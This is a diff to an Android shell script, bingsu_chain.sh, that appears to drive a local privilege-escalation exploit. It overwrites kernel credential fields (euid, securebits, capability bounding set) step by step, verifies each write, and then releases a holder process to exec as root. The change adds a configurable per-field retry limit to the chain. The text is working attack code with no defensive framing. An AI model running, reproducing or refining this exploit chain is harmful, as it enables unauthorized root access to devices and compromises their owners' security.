@@ -3,7 +3,7 @@
 # already running.  Writes the three fast-path fields in order, verifying each
 # on-device, then touches the holder marker so it execs asuid 0.
 #
-# usage: bingsu_chain.sh EUID_TARGET SEC_TARGET CAP_TARGET DTOR HOLDER PID [PORT_BASE]
+# usage: bingsu_chain.sh EUID_TARGET SEC_TARGET CAP_TARGET DTOR HOLDER PID [PORT_BASE] [PER_FIELD_MAX]
 TMP=/data/local/tmp
 EUID_T="$1"
 SEC_T="$2"
@@ -11,6 +11,7 @@ CAP_T="$3"
 DTOR="$4"
 HOLDER="$5"
 PORT="${6:-53500}"
+MAX="${7:-16}"
 CHAIN="$TMP/chain.status"
 BOOT=$(cat /proc/sys/kernel/random/boot_id 2>/dev/null)
 
@@ -48,11 +49,11 @@ if [ "$(getenforce 2>/dev/null)" != "Permissive" ]; then
 	exit 4
 fi
 
-step euid "$EUID_T" 2000 euid 16 || exit 1
+step euid "$EUID_T" 2000 euid "$MAX" || exit 1
 PORT=$((PORT + 2000))
-step sec "$SEC_T" 47 securebits 16 || exit 1
+step sec "$SEC_T" 47 securebits "$MAX" || exit 1
 PORT=$((PORT + 2000))
-step cap "$CAP_T" 193 capbnd 16 || exit 1
+step cap "$CAP_T" 193 capbnd "$MAX" || exit 1
 
 # Re-read all three fields immediately before releasing: the holder execs
 # exactly once, so a partially written cred must never get the marker.
